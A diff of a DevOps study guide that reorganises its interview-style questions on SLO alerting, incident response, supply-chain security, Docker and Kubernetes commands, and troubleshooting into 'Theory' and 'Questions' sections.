 
-**Interview question**
+2. The error budget ran out with no page. Which alerts were missing?
 
-*Your alert pages at a burn rate of 14.4. At the end of the month the error budget is completely used up, but nobody was ever paged. How is that possible, and which alerts were missing?*
+Your alert pages at a burn rate of 14.4. At the end of the month the error budget is completely used up, but nobody was ever paged. How is that possible, and which alerts were missing?
+
+#### 1. Alert on Slow Burns Too **Burn rate 2 never pages**
 
 1. **The alert looks only for fast burning.** A constant burn rate of 2 never reaches 14.4, but it uses the 30-day budget in 15 days.
 2. **Typical sources of a slow burn**: one broken endpoint with little traffic, one unhealthy Pod out of thirty, a client version that sends invalid requests.
 3. **Missing alerts**: a slower and longer window for medium burning (6× over six hours), and a *ticket*, not a page, for a burn rate of 1 over three days. Nobody has to get up for it, but somebody must look at it on a working day.
 4. **Also missing**: a weekly look at the remaining budget. The number exists to steer decisions, not only to trigger alarms.
-
-**Answer — how long until the budget is gone?**
 
 ```javascript
 const daysLeft = (burnRate, windowDays = 30) => windowDays / burnRate;
@@ -5096,6 +5244,8 @@ for (const r of [1, 2, 6, 14.4]) console.log(`${r}x: ${daysLeft(r).toFixed(1)} d
 <a id="40-incidents-postmortems"></a>
 
 ## 40. Incident Response, Runbooks & Blameless Postmortems
+
+### Theory
 
 - **Priority #1** `mitigate first, root-cause later` <!-- great -->
 - **Roles** `Incident Commander + Comms + Ops` <!-- good -->
@@ -5133,7 +5283,7 @@ print(f"MTTD: {mttd}m | MTTR (user impact): {mttr}m")
 >
 > **Never write "Be more careful next time" as a postmortem action item.** "Be more careful" is not an engineering control — add a linter rule, a CI gate, a `prevent_destroy` guardrail, or a canary check instead.
 
-### A runbook that works at 3 AM
+#### A runbook that works at 3 AM
 
 A runbook is a short page linked from the alert. The reader is tired and may never have seen this service. Keep it to what this person needs in the first ten minutes:
 
@@ -5152,15 +5302,17 @@ RUNBOOK  CheckoutBudgetBurnFast                         owner: team-payments
 
 Test it like code: let a new colleague follow it during a planned exercise. Every place where they ask a question is a bug in the runbook.
 
-**Interview question**
+### Questions
 
-*At 2:14 PM you deploy v2.8.0 of `checkout-api`. At 2:18 PM your SLO burn-rate alert fires: 5xx rate jumped from 0.05% to 8%. Walk through your first 5 minutes.*
+1. Errors jump after your deploy. Walk through the first 5 minutes
+
+At 2:14 PM you deploy v2.8.0 of `checkout-api`. At 2:18 PM your SLO burn-rate alert fires: 5xx rate jumped from 0.05% to 8%. Walk through your first 5 minutes.
+
+#### 1. Mitigate Before You Diagnose **Roll back within minutes**
 
 1. **Minute 0–1**: Declare an incident in the team channel, acknowledge the page, and check recent deploys/config changes (v2.8.0 just landed 4 minutes ago).
 2. **Minute 1–3**: **Mitigate immediately** — roll back to v2.7.9 (`kubectl rollout undo` or GitOps `git revert`) or flip the release feature flag off.
 3. **Minute 3–5**: Watch the 5xx dashboard return to baseline (`0.05%`), post an all-clear status update, and *only now* inspect the captured logs/traces from v2.8.0 to find the root cause and write a regression test.
-
-**Answer — score postmortem action items for systemic quality**
 
 ```python
 actions = [
@@ -5175,9 +5327,11 @@ for item, systemic in actions:
 # [SYSTEMIC] Add prevent_destroy = true lifecycle block to prod RDS
 ```
 
-**Interview question**
+2. A rollback did not lower the error rate. What do you check and say?
 
-*A deploy at 14:14 seems to cause errors. At 14:20 you roll back to the previous version. At 14:27 the error rate is still 8%. What do you check, and what do you say in the incident channel?*
+A deploy at 14:14 seems to cause errors. At 14:20 you roll back to the previous version. At 14:27 the error rate is still 8%. What do you check, and what do you say in the incident channel?
+
+#### 1. Compare Running with Expected **Deploy is likely not alone**
 
 1. **Say it first**: "Rollback finished at 14:20, errors unchanged at 8%, so the deploy is probably not the only cause. Next check: what else changed. Next update at 14:40." This keeps ten people from guessing in ten directions.
 2. **Did the rollback really happen?** Look at the version that serves traffic, not at the command. GitOps may have put the new version back (§33), or the rollout is stuck.
@@ -5185,8 +5339,6 @@ for item, systemic in actions:
 4. **What else changed around 14:14?** Other teams' deploys, a certificate that expired, a quota, a cloud incident, a marketing mail that doubled the traffic. "After" does not mean "because of".
 5. **Switch the goal**: if you do not find the cause in a few minutes, reduce the damage in another way: turn off the feature, shed load, move traffic to another region.
 6. **For the postmortem**: note 14:27 as the moment when the first theory was wrong. Teams often lose the most time by staying with the first theory.
-
-**Answer — compare what runs with what should run**
 
 ```bash
 kubectl get pods -l app=checkout-api -o custom-columns='POD:.metadata.name,IMAGE:.spec.containers[0].image,START:.status.startTime'
@@ -5199,6 +5351,8 @@ kubectl get pods -l app=checkout-api -o custom-columns='POD:.metadata.name,IMAGE
 <a id="41-supply-chain-security"></a>
 
 ## 41. DevSecOps & Supply-Chain Security
+
+### Theory
 
 - **SCA** `scan lockfiles & images (Trivy / Dependabot)` <!-- great -->
 - **SBOM** `CycloneDX / SPDX bill of materials` <!-- good -->
@@ -5247,7 +5401,7 @@ gh attestation verify oci://ghcr.io/acme/orders@sha256:7d3e9f8c... --repo acme/o
 >
 > **Always sign the immutable `@sha256:...` digest, never a mutable tag like `:1.4.2`.** Signing a tag does not stop an attacker from moving the tag to a malicious image.
 
-### Refuse everything that is not proven
+#### Refuse everything that is not proven
 
 Signing without checking has no effect. The check belongs into the cluster, at the moment when a Pod is created. With Kyverno it is one object:
 
@@ -5283,13 +5437,15 @@ spec:
 2. **Plan the emergency**: when the policy controller is down, are Pods refused or allowed? Decide it on purpose and write it into a runbook.
 3. **Know what is not covered**: the policy above speaks only about your own images. Decide separately about images from outside: allow only your registry mirror (§19).
 
-**Interview question**
+### Questions
 
-*A new critical vulnerability is announced in `openssl 3.0.12`. How does an organization with SBOMs find out in minutes whether it is affected, and why does it take days without them?*
+1. How do SBOMs show in minutes whether a new flaw affects you?
+
+A new critical vulnerability is announced in `openssl 3.0.12`. How does an organization with SBOMs find out in minutes whether it is affected, and why does it take days without them?
+
+#### 1. Query the SBOM Index **Seconds instead of days**
 
 With SBOMs stored per deployed image digest, you query your SBOM index for `openssl==3.0.12`, get the exact list of affected services in seconds, bump the base image in their Dockerfiles, and let CI rebuild, re-scan, sign, and roll out cleanly. Without SBOMs, engineers have to manually inspect 40 repositories and SSH/exec into clusters guessing which containers include OpenSSL.
-
-**Answer — query an SBOM inventory for a vulnerable package**
 
 ```javascript
 // One SBOM per deployed digest, reduced to what the question needs
@@ -5320,13 +5476,15 @@ affected = [s["service"] for s in sbom if s["packages"].get("openssl") == "3.0.1
 print("Affected services:", affected)   # Affected services: ['orders', 'gateway']
 ```
 
-**Interview question**
+2. A trusted scanner action turned malicious. Which defences work?
 
-*In March 2026 the version tags of a widely used security-scanner action were moved to malicious code. Thousands of pipelines ran it. Your pipeline contained the line below, in the job that also pushes images and has cloud access. Which measures would have prevented the damage, which would only have reduced it, and which would not have helped at all?*
+In March 2026 the version tags of a widely used security-scanner action were moved to malicious code. Thousands of pipelines ran it. Your pipeline contained the line below, in the job that also pushes images and has cloud access. Which measures would have prevented the damage, which would only have reduced it, and which would not have helped at all?
 
 ```yaml
 - uses: aquasecurity/trivy-action@0.28.0
 ```
+
+#### 1. Pin the SHA, Isolate Jobs **Moved tags lose their effect**
 
 1. **Prevented: pinning by commit SHA** (or a workflow lockfile). A moved tag changes nothing for a SHA.
 2. **Prevented: separate jobs.** The scanner needs to read the image and nothing else. In its own job, with `permissions: contents: read` and no secrets, there is nothing to steal.
@@ -5334,8 +5492,6 @@ print("Affected services:", affected)   # Affected services: ['orders', 'gateway
 4. **Reduced: a limit on outgoing network traffic** from the runner. The stolen data could not leave, or the attempt would have been visible.
 5. **Did not help: signing your images.** The attacker ran *inside* your trusted pipeline. Everything it built would have a correct signature and correct provenance.
 6. **Did not help: trusting the name.** It was a serious security company. The question is never "is the vendor trustworthy?" but "what can this step do if it is not?".
-
-**Answer — the same scan with nothing to steal**
 
 ```yaml
 scan:
@@ -5363,7 +5519,9 @@ A one-screen developer cheat sheet, a symptom-to-solution troubleshooting playbo
 
 ## 42. DevOps, Docker & Kubernetes Cheat Sheet
 
-### Everyday Docker commands
+### Theory
+
+#### Everyday Docker commands
 
 ```bash
 # Build cleanly with multi-stage target and BuildKit secret
@@ -5382,7 +5540,7 @@ docker inspect api --format 'exit={{.State.ExitCode}} oom={{.State.OOMKilled}}'
 # exit=137 oom=true
 ```
 
-### Everyday `kubectl` commands
+#### Everyday `kubectl` commands
 
 ```bash
 # 1. Check pod health, restarts, and readiness
@@ -5418,7 +5576,7 @@ kubectl diff -f deployment.yaml
 kubectl auth can-i delete pods -n prod
 ```
 
-### Exit codes & production defaults to memorise
+#### Exit codes & production defaults to memorise
 
 1. **Exit `0`**: Clean shutdown (app handled `SIGTERM` and exited gracefully).
 2. **Exit `1`**: Application startup or runtime crash — read `kubectl logs --previous`.
@@ -5428,7 +5586,7 @@ kubectl auth can-i delete pods -n prod
 6. **Exit `255`** with `exec format error`: image built for another CPU type.
 7. **Production Pod defaults**: Always set `runAsNonRoot: true`, `readOnlyRootFilesystem: true` (plus `/tmp` `emptyDir`), `capabilities.drop: ["ALL"]`, separate `/healthz` and `/readyz` probes, CPU `requests` (often without tight CPU `limits`), memory `requests` + `limits`, a 5s `preStop` hook, a `PodDisruptionBudget`, and `@sha256:...` pinned image digests.
 
-### A production-ready Deployment to copy
+#### A production-ready Deployment to copy
 
 Every line here was explained in one of the topics. Replace the name, the digest, and the numbers.
 
@@ -5506,7 +5664,7 @@ spec:
     matchLabels: { app: orders-api }
 ```
 
-### Pull request checklist for delivery changes
+#### Pull request checklist for delivery changes
 
 1. **Dockerfile**: dependencies copied before source; exec-form `CMD`; numeric `USER`; no secret in `ARG` or `ENV`; `.dockerignore` present.
 2. **Manifest**: image by digest; requests set; memory limit set; readiness probe is not the liveness probe; liveness checks nothing outside the process.
@@ -5518,6 +5676,8 @@ spec:
 <a id="43-decision-playbook"></a>
 
 ## 43. Pattern-Recognition & Troubleshooting Playbook
+
+### Theory
 
 When you see a symptom or design question, reach for the matching mechanism:
 
@@ -5546,7 +5706,7 @@ When you see a symptom or design question, reach for the matching mechanism:
 23. **`df` says full, `du` finds nothing** → A deleted file is still open in some process (§17).
 24. **Rollback did not help** → Check what really runs; then migrations, flags, configuration, and other changes at the same time (§40).
 
-### Ten mistakes that cause real outages
+#### Ten mistakes that cause real outages
 
 1. **Liveness probe that checks the database.** One slow query restarts the whole fleet (§11).
 2. **No timeout on an outgoing call.** One slow service stops all others (§26).
@@ -5563,7 +5723,9 @@ When you see a symptom or design question, reach for the matching mechanism:
 
 ## 44. Where to Go Next
 
-### Practice: one small service, all the way
+### Theory
+
+#### Practice: one small service, all the way
 
 Take any small HTTP service you have written and do these steps in order. Each step has a test that tells you when you are done.
 
@@ -5576,7 +5738,7 @@ Take any small HTTP service you have written and do these steps in order. Each s
 7. **Migration** (§35): rename a column while a script reads and writes all the time. *Test:* zero errors in the script.
 8. **Observe** (§37–§39): RED metrics, one trace across two services, one SLO with an alert. *Test:* add 300 ms of delay in one place and let a colleague find it using only the dashboards.
 
-### Sources worth your time
+#### Sources worth your time
 
 1. [DevOps Course Catalog](devops-courses.html) — return to the TechToday DevOps hub.
 2. [Kubernetes Official Documentation](https://kubernetes.io/docs/concepts/) — authoritative reference for workloads, networking, probes, and security contexts.
